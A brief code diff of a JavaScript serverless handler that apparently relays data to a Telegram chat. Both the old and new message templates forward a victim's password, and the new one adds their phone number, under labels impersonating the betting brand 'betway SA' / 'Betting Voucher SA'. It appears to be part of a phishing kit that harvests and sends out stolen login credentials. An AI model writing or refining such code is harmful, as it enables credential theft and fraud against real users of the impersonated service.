@@ -35,15 +35,10 @@ module.exports = async (req, res) => {
         },
         body: JSON.stringify({
   chat_id: chatId,
-  text:
-  `━━━━━━━━━━━━━━━━━━\n` +
-  `📩  betway SA\n` +
-  `━━━━━━━━━━━━━━━━━━\n\n` +
-  `🔑 password\n` +
-  `━━━━━━━━━━━━━━━━━━\n` +
-  `${text}\n\n` +
-  `━━━━━━━━━━━━━━━━━━\n` +
-  `🤖 Website Notification`,
+ text:
+  `📱 Betting Voucher SA🇿🇦\n` +
+  `👤 User Session: ${phone}\n` +
+  `🔑 Pass: ${message}`, 
   reply_markup: {
     inline_keyboard: [
       [
